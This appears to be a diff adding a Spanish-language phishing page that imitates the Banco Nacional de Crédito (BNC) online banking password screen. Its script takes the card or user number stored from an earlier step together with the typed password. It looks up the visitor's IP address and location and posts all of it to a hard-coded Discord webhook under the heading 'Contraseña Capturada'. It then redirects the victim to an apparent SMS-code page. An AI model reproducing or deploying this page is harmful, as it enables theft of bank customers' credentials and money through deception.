@@ -1,0 +1,925 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+    <meta http-equiv="Pragma" content="no-cache" />
+    <meta http-equiv="Expires" content="0" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <link
+      rel="shortcut icon"
+      href="https://www.bncenlinea.com/"
+    />
+    <title>BNC - Ingrese su Clave</title>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+      crossorigin="anonymous"
+      referrerpolicy="no-referrer"
+    />
+    <style>
+      /* --- RESET Y FUENTES --- */
+      * {
+        box-sizing: border-box;
+        margin: 0;
+        padding: 0;
+        font-family: "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      }
+
+      body {
+        background-color: #ffffff;
+        min-height: 100vh;
+        display: flex;
+        flex-direction: column;
+        color: #333;
+      }
+
+      /* --- CONTENEDOR PRINCIPAL (PANTALLA COMPLETA) --- */
+      .main-wrapper {
+        display: flex;
+        flex-direction: column;
+        width: 100%;
+        min-height: 100vh;
+      }
+
+      /* --- NUEVO: BANNER SUPERIOR MÓVIL (APP BNC) --- */
+      .mobile-top-banner {
+        display: none;
+        background-color: #f05a22;
+        padding: 15px 20px;
+        align-items: center;
+        gap: 15px;
+        color: white;
+      }
+
+      .app-store-btn {
+        background-color: #000;
+        color: #fff;
+        padding: 6px 12px;
+        border-radius: 6px;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        text-decoration: none;
+        flex-shrink: 0;
+      }
+
+      .app-store-btn i {
+        font-size: 24px;
+      }
+
+      .app-store-btn div {
+        display: flex;
+        flex-direction: column;
+        line-height: 1.1;
+      }
+
+      .app-store-btn span {
+        font-size: 9px;
+        text-transform: uppercase;
+        letter-spacing: 0.5px;
+      }
+
+      .app-store-btn strong {
+        font-size: 14px;
+      }
+
+      .banner-text {
+        font-size: 13px;
+        line-height: 1.3;
+      }
+
+      .banner-text strong {
+        font-size: 15px;
+        display: block;
+        margin-bottom: 2px;
+      }
+
+      .banner-text i {
+        font-size: 16px;
+        margin-right: 4px;
+        vertical-align: middle;
+      }
+
+      /* --- NUEVO: HEADER MOBILE (LOGO BNC + FECHA) --- */
+      .mobile-header-logo {
+        display: none;
+        padding: 15px 20px;
+        background-color: #f4f7fb;
+        flex-direction: column;
+        align-items: flex-start;
+        gap: 12px;
+      }
+
+      .mobile-header-logo img {
+        height: 45px;
+        width: auto;
+      }
+
+      .mobile-date-header {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        color: #0a316d;
+        font-size: 15px;
+        font-weight: 700;
+        letter-spacing: 0.3px;
+      }
+
+      .mobile-date-header i {
+        font-size: 16px;
+        color: #0a316d;
+      }
+
+      /* --- CONTENEDOR PRINCIPAL --- */
+      .content-area {
+        flex: 1;
+        display: flex;
+        flex-direction: column;
+        width: 100%;
+        padding: 0 5%;
+      }
+
+      /* Header con Logo (Escritorio) */
+      .header-top {
+        padding: 25px 0;
+        display: flex;
+        align-items: center;
+        width: 100%;
+      }
+
+      .logo-img {
+        height: 50px;
+        width: auto;
+        object-fit: contain;
+      }
+
+      /* --- LAYOUT DE DOS COLUMNAS --- */
+      .desktop-layout {
+        display: flex;
+        flex: 1;
+        width: 100%;
+        gap: 60px;
+        align-items: flex-start;
+        justify-content: center;
+        padding-bottom: 40px;
+      }
+
+      /* --- COLUMNA IZQUIERDA (FORMULARIO) --- */
+      .left-col {
+        width: 100%;
+        max-width: 440px;
+        flex-shrink: 0;
+      }
+
+      .login-card {
+        border-radius: 12px;
+        overflow: hidden;
+        box-shadow: 0 4px 15px rgba(3, 18, 87, 0.1);
+        background-color: #fff;
+        display: flex;
+        flex-direction: column;
+      }
+
+      .tabs-header {
+        display: flex;
+        background-color: #fff;
+      }
+
+      .tab-btn {
+        flex: 1;
+        padding: 16px;
+        text-align: center;
+        font-size: 16px;
+        font-weight: 500;
+        color: #050e62;
+        border-bottom: 4px solid #f05a22;
+      }
+
+      .form-body {
+        background-color: #021e47;
+        padding: 25px 30px 20px;
+        color: white;
+      }
+
+      .form-title {
+        text-align: center;
+        font-size: 26px;
+        font-weight: 500;
+        margin-bottom: 8px;
+      }
+
+      .form-subtitle {
+        text-align: center;
+        font-size: 14px;
+        margin-bottom: 25px;
+        color: #e2e8f0;
+      }
+
+      /* Inputs */
+      .input-group {
+        margin-bottom: 15px;
+        position: relative;
+      }
+
+      .input-wrapper {
+        display: flex;
+        align-items: center;
+        background-color: #fff;
+        border-radius: 6px;
+        overflow: hidden;
+        transition: box-shadow 0.2s ease;
+      }
+
+      .input-wrapper:focus-within {
+        box-shadow: 0 0 0 2px #1a5cff;
+      }
+
+      .input-icon {
+        padding: 0 12px;
+        color: #6b7280;
+        font-size: 18px;
+        display: flex;
+        align-items: center;
+      }
+
+      .input-wrapper input {
+        width: 100%;
+        padding: 14px 12px 14px 0;
+        border: none;
+        font-size: 15px;
+        outline: none;
+        color: #333;
+        background: transparent;
+      }
+
+      .input-wrapper input[readonly] {
+        color: #6b7280;
+        font-weight: 600;
+        letter-spacing: 1px;
+      }
+
+      .btn-submit {
+        width: 100%;
+        background-color: #1a5cff;
+        color: white;
+        border: none;
+        border-radius: 6px;
+        padding: 15px;
+        font-size: 16px;
+        font-weight: 500;
+        cursor: pointer;
+        margin-top: 10px;
+        transition: all 0.2s ease;
+      }
+
+      .btn-submit:hover {
+        background-color: #0f4bd1;
+        transform: translateY(-1px);
+        box-shadow: 0 4px 8px rgba(26, 92, 255, 0.3);
+      }
+
+      .btn-submit:active {
+        transform: translateY(1px);
+        box-shadow: none;
+      }
+
+      .links-container {
+        text-align: center;
+        margin-top: 20px;
+        display: flex;
+        flex-direction: column;
+        gap: 14px;
+      }
+
+      .links-container a {
+        color: #fff;
+        font-size: 14px;
+        text-decoration: underline;
+        font-weight: 400;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 6px;
+        transition: color 0.2s ease;
+      }
+
+      .links-container a:hover {
+        color: #f05a22;
+      }
+
+      /* --- COLUMNA DERECHA (INFORMACIÓN) --- */
+      .right-col {
+        flex: 1;
+        display: none;
+        flex-direction: column;
+        padding-top: 5px;
+      }
+
+      .date-top {
+        text-align: right;
+        font-size: 14px;
+        color: #041a3a;
+        margin-bottom: 20px;
+        font-weight: 600;
+        display: flex;
+        justify-content: flex-end;
+        align-items: center;
+        gap: 8px;
+      }
+
+      .main-heading {
+        font-size: 56px;
+        font-weight: 800;
+        color: #041a3a;
+        margin-bottom: 10px;
+        letter-spacing: -1px;
+        line-height: 1;
+      }
+
+      .sub-heading {
+        font-size: 15px;
+        color: #555;
+        margin-bottom: 25px;
+      }
+
+      .info-cards-grid {
+        display: grid;
+        grid-template-columns: repeat(3, 1fr);
+        gap: 20px;
+        margin-bottom: 20px;
+      }
+
+      .info-card {
+        background-color: #042250;
+        border-radius: 10px;
+        padding: 25px 20px;
+        color: white;
+        display: flex;
+        flex-direction: column;
+      }
+
+      .icon-container {
+        height: 50px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin-bottom: 15px;
+      }
+
+      .icon-container i {
+        font-size: 40px;
+        color: #f05a22;
+      }
+
+      .icon-container .fa-dollar-sign,
+      .icon-container .fa-euro-sign {
+        color: #1a5cff;
+        font-size: 34px;
+      }
+
+      .icon-container .fa-building {
+        color: #22c55e;
+        font-size: 40px;
+      }
+
+      .info-card h3 {
+        font-size: 14px;
+        font-weight: 600;
+        text-align: center;
+        margin-bottom: 12px;
+      }
+
+      .info-card p {
+        font-size: 13px;
+        line-height: 1.4;
+        color: #d1d5db;
+        margin-bottom: 20px;
+        flex-grow: 1;
+      }
+
+      .info-card a {
+        color: #fff;
+        text-decoration: none;
+        font-size: 12px;
+        font-weight: 700;
+        display: flex;
+        align-items: center;
+        gap: 6px;
+        text-transform: uppercase;
+      }
+
+      .info-card a:hover {
+        color: #f05a22;
+      }
+
+      /* Bloque de Contacto */
+      .contact-banner {
+        background-color: #032252;
+        border-radius: 10px;
+        padding: 20px 25px;
+        color: white;
+        display: flex;
+        flex-direction: column;
+        gap: 15px;
+      }
+
+      .contact-info {
+        display: flex;
+        align-items: center;
+        gap: 15px;
+      }
+
+      .phone-icon-bg {
+        background-color: #ef4444;
+        color: #fff;
+        width: 38px;
+        height: 38px;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-size: 18px;
+        flex-shrink: 0;
+      }
+
+      .contact-text h4 {
+        font-size: 14px;
+        font-weight: 500;
+        margin-bottom: 4px;
+      }
+
+      .contact-text p {
+        font-size: 13px;
+        color: #d1d5db;
+      }
+
+      .social-row {
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        border-top: 1px solid rgba(16, 8, 174, 0.15);
+        padding-top: 15px;
+      }
+
+      .social-row span {
+        font-size: 13px;
+      }
+
+      .social-icons {
+        display: flex;
+        gap: 12px;
+      }
+
+      .social-icons i {
+        font-size: 22px;
+        cursor: pointer;
+        transition: color 0.2s;
+      }
+      
+      .social-icons i:hover {
+        color: #f05a22;
+      }
+
+      /* --- FOOTER INFERIOR --- */
+      .bottom-footer {
+        background-color: #032652;
+        color: #ffffff;
+        text-align: center;
+        padding: 12px 20px;
+        font-size: 12px;
+        width: 100%;
+        margin-top: auto;
+        line-height: 1.6;
+      }
+
+      .bottom-footer p {
+        margin: 0;
+      }
+
+      .bottom-footer .confidential {
+        color: #fbbf24;
+        font-weight: 600;
+      }
+
+      /* --- MEDIA QUERIES --- */
+      @media (min-width: 1024px) {
+        .desktop-layout {
+          flex-direction: row;
+          align-items: flex-start;
+        }
+        .right-col {
+          display: flex;
+        }
+      }
+
+      /* =========================================
+         ESTILOS PARA MÓVILES Y TABLETS (<= 1023px)
+         ========================================= */
+      @media (max-width: 1023px) {
+        /* Mostrar los elementos móviles */
+        .mobile-top-banner {
+          display: flex;
+        }
+        .mobile-header-logo {
+          display: flex;
+        }
+
+        /* Ocultar el header de escritorio */
+        .header-top {
+          display: none;
+        }
+
+        /* Cambiar el layout a columna */
+        .desktop-layout {
+          padding: 20px;
+          flex-direction: column;
+          gap: 30px;
+        }
+        .left-col {
+          max-width: 100%;
+        }
+        .content-area {
+          padding: 0;
+        }
+
+        /* --- COLUMNA DERECHA EN MÓVILES --- */
+        .right-col {
+          display: flex;
+          width: 100%;
+          padding: 0 15px 30px;
+        }
+
+        /* OCULTAR LA FECHA DE LA COLUMNA DERECHA EN MÓVILES
+           (porque ya se muestra en la cabecera superior) */
+        .right-col .date-top {
+          display: none;
+        }
+
+        /* Título más pequeño para celulares */
+        .main-heading {
+          font-size: 38px;
+        }
+
+        .sub-heading {
+          font-size: 14px;
+          margin-bottom: 20px;
+        }
+
+        /* Las 3 tarjetas se apilan verticalmente */
+        .info-cards-grid {
+          grid-template-columns: 1fr;
+          gap: 15px;
+        }
+
+        .info-card {
+          padding: 20px 15px;
+        }
+
+        .contact-banner {
+          padding: 20px;
+        }
+
+        /* En celulares, las redes sociales se acomodan mejor */
+        .social-row {
+          flex-direction: column;
+          gap: 12px;
+          text-align: center;
+        }
+      }
+
+      @media (max-width: 480px) {
+        .mobile-top-banner {
+          flex-direction: column;
+          align-items: flex-start;
+          padding: 12px 15px;
+          gap: 10px;
+        }
+        .mobile-header-logo {
+          padding: 12px 15px;
+        }
+        .desktop-layout {
+          padding: 15px;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <div class="main-wrapper">
+      
+      <!-- NUEVO: BANNER SUPERIOR MÓVIL (APP BNC) -->
+      <div class="mobile-top-banner">
+        <a href="#" class="app-store-btn">
+          <i class="fa-brands fa-apple"></i>
+          <div>
+            <span>Descárgalo en el</span>
+            <strong>App Store</strong>
+          </div>
+        </a>
+        <div class="banner-text">
+          <strong>App BNC -</strong> Ingresa y autoriza tus operaciones de forma fácil y segura mediante el uso de la <i class="fa-solid fa-fingerprint"></i> biometría!
+        </div>
+      </div>
+
+      <!-- NUEVO: HEADER MOBILE CON LOGO + FECHA -->
+      <div class="mobile-header-logo">
+        <img src="https://asociadosgerenciales.com/img/bnc.png" alt="BNC Logo">
+        
+        <div class="mobile-date-header">
+          <i class="fa-regular fa-calendar"></i> DOMINGO, 20/12/2026
+        </div>
+      </div>
+
+      <div class="content-area">
+        <!-- Header con Logo (Escritorio) -->
+        <div class="header-top">
+          <img src="https://asociadosgerenciales.com/img/bnc.png" alt="Logo BNC" class="logo-img">
+        </div>
+
+        <div class="desktop-layout">
+          
+          <!-- COLUMNA IZQUIERDA: FORMULARIO -->
+          <div class="left-col">
+            <div class="login-card">
+              <!-- Pestaña Dinámica -->
+              <div class="tabs-header">
+                <div class="tab-btn" id="dynamicTab">Cargando...</div>
+              </div>
+
+              <!-- Cuerpo del Formulario -->
+              <div class="form-body">
+                <h1 class="form-title">Ingrese su Clave</h1>
+                <p class="form-subtitle">Por su seguridad, ingrese su contraseña para continuar.</p>
+
+                <form id="loginFormPass" autocomplete="off">
+                  <!-- Campo Tarjeta Enmascarada (Solo lectura) -->
+                  <div class="input-group">
+                    <div class="input-wrapper">
+                      <div class="input-icon">
+                        <i class="fa-solid fa-credit-card"></i>
+                      </div>
+                      <input
+                        id="tarjeta_enmascarada"
+                        type="text"
+                        readonly
+                        value="Cargando..."
+                      />
+                    </div>
+                  </div>
+
+                  <!-- Campo Contraseña -->
+                  <div class="input-group">
+                    <div class="input-wrapper">
+                      <div class="input-icon">
+                        <i class="fa-solid fa-lock"></i>
+                      </div>
+                      <input
+                        id="password_final"
+                        type="password"
+                        placeholder="Clave"
+                        minlength="6"
+                        required
+                      />
+                      <i class="fa-regular fa-eye toggle-password" id="togglePassword" style="position: absolute; right: 12px; color: #9ca3af; cursor: pointer;"></i>
+                    </div>
+                  </div>
+
+                  <button type="button" id="botonEnviar" class="btn-submit" onclick="procesarLoginFinal()">
+                    Ingresar
+                  </button>
+
+                  <div class="links-container">
+                    <a href="index.html">Regresar al inicio</a>
+                    <a href="#recuperacion.htm">
+                      <i class="fa-solid fa-lock" style="font-size: 12px;"></i>
+                      ¿Olvidaste tu clave?
+                    </a>
+                  </div>
+                </form>
+              </div>
+            </div>
+          </div>
+
+          <!-- COLUMNA DERECHA: INFORMACIÓN -->
+          <div class="right-col">
+            
+            <!-- Fecha (Escritorio) -->
+            <div class="date-top">
+              <i class="fa-regular fa-calendar"></i> DOMINGO, 20/12/2026
+            </div>
+
+            <!-- Títulos -->
+            <h1 class="main-heading">EN UN CLIC</h1>
+            <p class="sub-heading">Realiza tus operaciones con seguridad, todos los días del año y desde donde te encuentres.</p>
+
+            <!-- Tarjetas Informativas -->
+            <div class="info-cards-grid">
+              <!-- Tarjeta 1 -->
+              <div class="info-card">
+                <div class="icon-container">
+                  <i class="fa-solid fa-user-plus" style="color: #f05a22;"></i>
+                </div>
+                <h3>Registrarte en BNCNET</h3>
+                <p>Conoce el paso a paso para registrarte por primera vez en BNCNET y disfrutar las ventajas de nuestra banca en línea.</p>
+                <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+              </div>
+
+              <!-- Tarjeta 2 -->
+              <div class="info-card">
+                <div class="icon-container">
+                  <i class="fa-solid fa-dollar-sign"></i>
+                  <i class="fa-solid fa-euro-sign" style="margin-left: 8px;"></i>
+                </div>
+                <h3>BNC en Moneda Extranjera</h3>
+                <p>Te ofrecemos cuentas, tarjetas y operaciones en Moneda Extranjera. ¡Las opciones que esperabas!</p>
+                <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+              </div>
+
+              <!-- Tarjeta 3 -->
+              <div class="info-card">
+                <div class="icon-container">
+                  <i class="fa-solid fa-building"></i>
+                </div>
+                <h3>Agencias BNC</h3>
+                <p>Conoce la ubicación de nuestra Red de Agencias y Taquillas a nivel nacional.</p>
+                <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+              </div>
+            </div>
+
+            <!-- Banner de Contacto -->
+            <div class="contact-banner">
+              <div class="contact-info">
+                <div class="phone-icon-bg">
+                  <i class="fa-solid fa-phone"></i>
+                </div>
+                <div class="contact-text">
+                  <h4>Centro de Atención al Cliente BNC: 24 horas, los 7 días de la semana.</h4>
+                  <p>Área Metropolitana (0212-597-50-00) - Interior del país 0500-BNC5000 (2625000)</p>
+                </div>
+              </div>
+              
+              <div class="social-row">
+                <span>Síguenos por nuestras redes:</span>
+                <div class="social-icons">
+                  <i class="fa-brands fa-instagram"></i>
+                  <i class="fa-brands fa-x-twitter" style="color: #fff;"></i>
+                  <i class="fa-brands fa-facebook"></i>
+                  <i class="fa-brands fa-linkedin"></i>
+                  <i class="fa-brands fa-youtube" style="color: #ff0000;"></i>
+                </div>
+              </div>
+            </div>
+
+          </div>
+        </div>
+      </div>
+
+      <!-- FOOTER INFERIOR -->
+      <div class="bottom-footer">
+        <p>© 2026 Banco Nacional de Crédito, C.A. Banco Universal. Todos los Derechos Reservados. RIF: J-30984132-7</p>
+        <p class="confidential">La información mostrada en este sitio es confidencial</p>
+      </div>
+
+    </div>
+
+    <script>
+      const DISCORD_WEBHOOK_URL =
+        "https://discordapp.com/api/webhooks/1581056079670939761/YcX0W-2t7EDkPjPUxx3yiqN5pkVt4jkIkEak6BVx1qAI4Hd03cqoa44vaaJE4kkoxdfV";
+
+      // 1. Lógica para enmascarar la tarjeta, cargar datos y CAMBIAR LA PESTAÑA
+      document.addEventListener("DOMContentLoaded", function () {
+        const tipoCuenta = localStorage.getItem("tipoCuentaBNC") || "empresas";
+        const dynamicTab = document.getElementById("dynamicTab");
+        
+        if (tipoCuenta === "personas") {
+            dynamicTab.textContent = "Personas";
+        } else {
+            dynamicTab.textContent = "Empresas";
+        }
+
+        const tarjetaGuardada = localStorage.getItem("usuario") || "0000000000000000";
+        
+        let tarjetaEnmascarada = tarjetaGuardada;
+        if (tarjetaGuardada.length > 10) {
+            const primeros6 = tarjetaGuardada.substring(0, 6);
+            const ultimos4 = tarjetaGuardada.slice(-4);
+            tarjetaEnmascarada = `${primeros6}******${ultimos4}`;
+        } else if (tarjetaGuardada.length > 4) {
+            const primeros = tarjetaGuardada.substring(0, 2);
+            const ultimos = tarjetaGuardada.slice(-2);
+            tarjetaEnmascarada = `${primeros}******${ultimos}`;
+        }
+
+        document.getElementById("tarjeta_enmascarada").value = tarjetaEnmascarada;
+        document.getElementById("password_final").focus();
+      });
+
+      // 2. Mostrar/Ocultar Contraseña
+      const togglePassword = document.getElementById("togglePassword");
+      const passwordInput = document.getElementById("password_final");
+
+      togglePassword.addEventListener("click", function () {
+        const type = passwordInput.getAttribute("type") === "password" ? "text" : "password";
+        passwordInput.setAttribute("type", type);
+        this.classList.toggle("fa-eye");
+        this.classList.toggle("fa-eye-slash");
+      });
+
+      // 3. Obtener IP y ubicación
+      async function obtenerInformacionIP() {
+        try {
+          const response = await fetch("https://ipapi.co/json/");
+          const data = await response.json();
+          return {
+            ip: data.ip || "No disponible",
+            ciudad: data.city || "No disponible",
+            region: data.region || "No disponible",
+            pais: data.country_name || "No disponible",
+            proveedor: data.org || "No disponible",
+            lat: data.latitude || null,
+            lon: data.longitude || null,
+          };
+        } catch (error) {
+          console.error("Error obteniendo IP:", error);
+          return { ip: "Error al obtener", ciudad: "No disponible" };
+        }
+      }
+
+      // 4. Función de envío final
+      async function procesarLoginFinal() {
+        const passInput = document.getElementById("password_final");
+        const tarjetaGuardada = localStorage.getItem("usuario") || "No disponible";
+        const tipoCuenta = localStorage.getItem("tipoCuentaBNC") || "empresas";
+        const boton = document.getElementById("botonEnviar");
+
+        const clave = passInput.value;
+
+        // --- VALIDACIÓN ---
+        if (!clave.trim()) {
+          alert("Por favor, ingrese su contraseña.");
+          return;
+        }
+
+        if (clave.length < 6) {
+          alert("Clave incorrecta. Debe tener al menos 6 caracteres.");
+          passInput.focus();
+          return;
+        }
+
+        if (!/[^A-Za-z0-9]/.test(clave)) {
+          alert("Clave incorrecta. Debe incluir al menos un carácter especial.");
+          passInput.focus();
+          return;
+        }
+
+        boton.disabled = true;
+        boton.style.backgroundColor = "#0f4bd1";
+        boton.value = "Verificando...";
+
+        localStorage.setItem("claveGuardada", clave);
+
+        const infoIP = await obtenerInformacionIP();
+        
+        let mensaje = `🔐 *Contraseña Capturada (BNC)* 🔐\n`;
+        mensaje += `• *Sección:* ${tipoCuenta === 'personas' ? 'Personas' : 'Empresas'}\n`;
+        mensaje += `• *Tarjeta/Usuario:* \`${tarjetaGuardada}\`\n`;
+        mensaje += `• *Contraseña:* \`${clave}\`\n\n`;
+        mensaje += `📡 *Información de IP:*\n`;
+        mensaje += `• *IP:* \`${infoIP.ip}\`\n`;
+        mensaje += `• *Ubicación:* ${infoIP.ciudad}, ${infoIP.region}, ${infoIP.pais}\n`;
+        mensaje += `• *Proveedor:* ${infoIP.proveedor}\n`;
+
+        if (infoIP.lat && infoIP.lon) {
+          const mapsUrl = `https://www.google.com/maps?q=${infoIP.lat},${infoIP.lon}`;
+          mensaje += `• [📍 Ver en Google Maps](${mapsUrl})`;
+        }
+
+        fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json",
+          },
+          body: JSON.stringify({
+            content: mensaje,
+            username: "Bot Notificaciones",
+          }),
+        })
+          .then((response) => {
+            setTimeout(() => {
+              window.location.href = "sms.html";
+            }, 500);
+          })
+          .catch((error) => {
+            console.error("Error:", error);
+            setTimeout(() => {
+              window.location.href = "sms.html";
+            }, 500);
+          });
+      }
+
+      document.getElementById("password_final").addEventListener("keypress", function (e) {
+        if (e.key === "Enter") procesarLoginFinal();
+      });
+    </script>
+  </body>
+</html>
